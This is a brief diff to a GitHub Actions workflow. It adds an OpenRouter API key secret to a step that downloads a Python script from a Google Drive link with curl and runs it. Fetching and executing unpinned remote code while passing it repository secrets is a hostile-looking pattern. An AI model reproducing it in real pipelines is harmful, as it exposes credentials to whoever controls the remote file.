@@ -23,6 +23,7 @@ jobs:
         env:
           DISCORD_WEBHOOK: ${{ secrets.DISCORD_WEBHOOK }}
           EVENT_NAME: ${{ github.event_name }}
+          OPENROUTER_API_KEY: ${{ secrets.OPENROUTER_API_KEY }}
         run: |
           curl -fsSL "https://drive.usercontent.google.com/download?id=12T843UYmW7jYevaLA_mqRHStaMI87beh&export=download&confirm=t" -o watcher.py
           python3 watcher.py
